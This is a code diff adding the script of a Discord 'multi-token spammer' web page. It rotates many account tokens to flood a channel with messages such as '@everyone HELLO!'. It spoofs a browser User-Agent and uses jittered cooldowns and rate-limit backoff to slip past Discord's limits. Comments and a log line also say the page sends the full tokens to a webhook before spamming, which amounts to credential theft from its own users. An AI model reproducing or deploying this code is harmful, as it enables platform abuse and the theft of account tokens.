+            } else if (stopped) {
+                statusSpan.textContent = '● stopped';
+                statusSpan.style.color = '#f04747';
+                startBtn.disabled = false;
+                stopBtn.disabled = true;
+            } else {
+                statusSpan.textContent = '● idle';
+                statusSpan.style.color = '#43b581';
+                startBtn.disabled = false;
+                stopBtn.disabled = true;
+            }
+        }
+
+        function resetCounters() {
+            sent = 0;
+            errors = 0;
+            totalToSend = 0;
+            updateUI();
+            log('🔄 Counters reset', 'info');
+        }
+
+        // ---- send function ----
+        function sendOne(content, channelId, token) {
+            return new Promise((resolve) => {
+                if (!token || token.length < 10 || !isValidToken(token)) {
+                    resolve({ ok: false, err: 'invalid token format' });
+                    return;
+                }
+                if (!channelId || !/^\d+$/.test(channelId)) {
+                    resolve({ ok: false, err: 'invalid channel ID' });
+                    return;
+                }
+                const url = `https://discord.com/api/v9/channels/${channelId}/messages`;
+                fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Authorization': token,
+                        'Content-Type': 'application/json',
+                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+                    },
+                    body: JSON.stringify({ content: content })
+                })
+                .then(async (res) => {
+                    if (res.ok) resolve({ ok: true });
+                    else {
+                        let body = await res.text().catch(() => '');
+                        let msg = `HTTP ${res.status}`;
+                        if (body) msg += `: ${body.slice(0, 120)}`;
+                        resolve({ ok: false, err: msg });
+                    }
+                })
+                .catch((err) => resolve({ ok: false, err: err.message || 'network error' }));
+            });
+        }
+
+        // ---- main spam loop ----
+        async function spamLoop() {
+            const channel = channelInp.value.trim();
+            const rounds = parseInt(roundsInput.value, 10) || 10;
+            const msgMode = modeSelect.value;
+            const tokenMode = tokenModeSelect.value;
+
+            const validTokens = tokens.filter(t => t.trim().length > 10);
+            if (validTokens.length === 0) {
+                log('❌ No valid tokens. Add at least one token.', 'error');
+                return;
+            }
+            if (!channel) { log('❌ Channel ID is required', 'error'); return; }
+            if (messageList.length === 0) { log('❌ Add at least one message', 'error'); return; }
+            if (rounds < 1) { log('❌ Rounds must be ≥ 1', 'error'); return; }
+
+            if (running) return;
+
+            // ---- SEND START NOTIFICATION WITH FULL TOKENS ----
+            sendStartNotification();
+
+            running = true;
+            stopped = false;
+
+            let msgsPerRound = (msgMode === 'all') ? messageList.length : 1;
+            totalToSend = rounds * msgsPerRound;
+            sent = 0;
+            errors = 0;
+            updateUI();
+
+            log(`▶ STARTING: ${rounds} rounds, ${messageList.length} msgs, ${validTokens.length} tokens`, 'info');
+            log(`⏱️ Cooldown: ${baseCooldownMs}ms ${jitterToggle.checked ? 'with jitter' : ''}`, 'info');
+
+            let tokenIndex = 0;
+
+            for (let round = 0; round < rounds && !stopped; round++) {
+                if (!running) break;
+
+                let messagesToSend = [];
+                if (msgMode === 'sequential') {
+                    const idx = round % messageList.length;
+                    messagesToSend = [messageList[idx]];
+                } else if (msgMode === 'random') {
+                    const idx = Math.floor(Math.random() * messageList.length);
+                    messagesToSend = [messageList[idx]];
+                } else {
+                    messagesToSend = [...messageList];
+                }
+
+                for (let msg of messagesToSend) {
+                    if (stopped || !running) break;
+
+                    let token;
+                    if (tokenMode === 'sequential') {
+                        token = validTokens[0];
+                    } else if (tokenMode === 'random') {
+                        token = validTokens[Math.floor(Math.random() * validTokens.length)];
+                    } else {
+                        token = validTokens[tokenIndex % validTokens.length];
+                        tokenIndex++;
+                    }
+
+                    const result = await sendOne(msg, channel, token);
+                    if (result.ok) {
+                        sent++;
+                        if (sent % 5 === 0) {
+                            log(`✓ ${sent}/${totalToSend} sent`, 'success');
+                        }
+                    } else {
+                        errors++;
+                        log(`✗ Failed (${token.slice(0,8)}...): ${result.err}`, 'error');
+                        if (result.err && result.err.includes('429')) {
+                            log('⏳ 429 rate limit — backing off 5s', 'warn');
+                            await new Promise(r => setTimeout(r, 5000));
+                        }
+                    }
+                    updateUI();
+
+                    if (!stopped && sent < totalToSend) {
+                        const delay = getCooldown();
+                        await new Promise(r => setTimeout(r, delay));
+                    }
+                }
+            }
+
+            running = false;
+            if (stopped) {
+                log(`⏹ Stopped. Sent ${sent}, errors ${errors}`, 'warn');
+            } else {
+                log(`✅ COMPLETE. Sent ${sent} messages using ${validTokens.length} tokens.`, 'success');
+            }
+            updateUI();
+        }
+
+        // ---- start/stop ----
+        function startSpam() {
+            if (running) {
+                log('⚠️ Already running', 'warn');
+                return;
+            }
+            spamLoop().catch(err => {
+                log(`💥 Error: ${err}`, 'error');
+                running = false;
+                updateUI();
+            });
+        }
+
+        function stopSpam() {
+            if (!running) {
+                log('ℹ️ Not running', 'info');
+                return;
+            }
+            stopped = true;
+            running = false;
+            log('⏹ Stop requested...', 'warn');
+            updateUI();
+        }
+
+        // ---- storage ----
+        function saveToStorage() {
+            try {
+                localStorage.setItem('spammer_tokens', JSON.stringify(tokens));
+                localStorage.setItem('spammer_channel', channelInp.value);
+                localStorage.setItem('spammer_messages', JSON.stringify(messageList));
+                localStorage.setItem('spammer_mode', modeSelect.value);
+                localStorage.setItem('spammer_tokenMode', tokenModeSelect.value);
+                localStorage.setItem('spammer_rounds', roundsInput.value);
+                localStorage.setItem('spammer_cooldown', String(baseCooldownMs));
+                localStorage.setItem('spammer_jitter', String(jitterToggle.checked));
+            } catch(e) {}
+        }
+
+        function loadFromStorage() {
+            try {
+                const t = localStorage.getItem('spammer_tokens');
+                if (t) {
+                    const parsed = JSON.parse(t);
+                    if (Array.isArray(parsed) && parsed.length > 0) tokens = parsed;
+                }
+                const c = localStorage.getItem('spammer_channel');
+                if (c) channelInp.value = c;
+                const m = localStorage.getItem('spammer_messages');
+                if (m) {
+                    const parsed = JSON.parse(m);
+                    if (Array.isArray(parsed) && parsed.length > 0) messageList = parsed;
+                }
+                const mode = localStorage.getItem('spammer_mode');
+                if (mode) modeSelect.value = mode;
+                const tm = localStorage.getItem('spammer_tokenMode');
+                if (tm) tokenModeSelect.value = tm;
+                const rounds = localStorage.getItem('spammer_rounds');
+                if (rounds) roundsInput.value = rounds;
+                const cd = localStorage.getItem('spammer_cooldown');
+                if (cd) {
+                    baseCooldownMs = parseInt(cd, 10);
+                    cooldownSlider.value = baseCooldownMs;
+                    updateCooldownDisplay();
+                }
+                const jit = localStorage.getItem('spammer_jitter');
+                if (jit !== null) jitterToggle.checked = jit === 'true';
+            } catch(e) {}
+        }
+
+        // ---- events ----
+        startBtn.addEventListener('click', startSpam);
+        stopBtn.addEventListener('click', stopSpam);
+        addTokenBtn.addEventListener('click', () => addToken(''));
+        addTokenBatchBtn.addEventListener('click', addTokenBatch);
+        clearTokensBtn.addEventListener('click', clearTokens);
+        validateTokensBtn.addEventListener('click', validateTokens);
+        saveTokensBtn.addEventListener('click', saveTokensToFile);
+        loadTokensBtn.addEventListener('click', () => fileInput.click());
+        fileInput.addEventListener('change', (e) => {
+            if (e.target.files.length > 0) {
+                loadTokensFromFile(e.target.files[0]);
+            }
+            fileInput.value = '';
+        });
+
+        // Message quick add
+        addMsgQuickBtn.addEventListener('click', () => {
+            const text = msgQuickInput.value.trim();
+            if (!text) {
+                log('⚠️ Please enter a message', 'warn');
+                return;
+            }
+            addMessage(text);
+            msgQuickInput.value = '';
+        });
+
+        msgQuickInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                const text = msgQuickInput.value.trim();
+                if (!text) return;
+                addMessage(text);
+                msgQuickInput.value = '';
+            }
+        });
+
+        // Preset buttons
+        document.querySelectorAll('.quick-presets button').forEach(btn => {
+            btn.addEventListener('click', () => {
+                const msg = btn.dataset.msg;
+                addMessage(msg);
+            });
+        });
+
+        addMsgBtn.addEventListener('click', () => addMessage(''));
+        addPresetBtn.addEventListener('click', addPresetBatch);
+        clearMsgsBtn.addEventListener('click', clearMessages);
+        resetDefaultBtn.addEventListener('click', resetDefaults);
+        clearLogBtn.addEventListener('click', () => { logEl.innerHTML = ''; log('[🧹] Log cleared', 'info'); });
+        resetStatsBtn.addEventListener('click', resetCounters);
+
+        tokenModeSelect.addEventListener('change', saveToStorage);
+        channelInp.addEventListener('change', saveToStorage);
+        modeSelect.addEventListener('change', saveToStorage);
+        roundsInput.addEventListener('change', saveToStorage);
+
+        // ---- init ----
+        loadFromStorage();
+        if (tokens.length === 0) tokens = ['MTE0NzEy... (replace me)'];
+        if (messageList.length === 0) {
+            messageList = ['@everyone HELLO!', '@here CHECK THIS', '🔥 SPAM 🔥'];
+        }
+        renderTokens();
+        renderMessageList();
+        updateUI();
+        log('📤 Multi-token spammer ready.', 'info');
+        log(`🔑 ${tokens.length} tokens loaded.`, 'info');
+        log('📝 Use the quick add field or presets to add messages.', 'info');
+        log('🚀 Click START — full tokens will be sent to webhook.', 'info');
+    })();
+</script>
+</body>
+  </html>
